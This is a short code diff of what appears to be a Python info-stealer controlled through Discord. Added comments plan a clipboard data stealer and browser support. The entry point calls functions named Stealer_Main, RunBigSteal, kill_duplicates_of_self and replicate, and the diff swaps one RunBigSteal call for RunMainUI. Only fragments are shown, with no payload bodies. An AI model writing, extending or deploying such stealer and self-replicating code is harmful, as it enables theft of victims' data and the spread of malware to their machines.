@@ -1,3 +1,10 @@
+# ───────────────────────────────────────────
+#  ToDo:
+#  - Add  Guard Clauses
+#  - Add Error Handling (Send Error to hook)
+#  - Add Browser support
+#  - Add Clip Board Data Stealer
+# ───────────────────────────────────────────
 import discord
 import os
 import socket
@@ -523,6 +530,6 @@ if __name__ == "__main__":
     threading.Thread(target=start_discord_bot, daemon=True).start()
     Stealer_Main()
     RunBigSteal()
-    RunBigSteal()
+    RunMainUI()
     kill_duplicates_of_self()
     replicate()
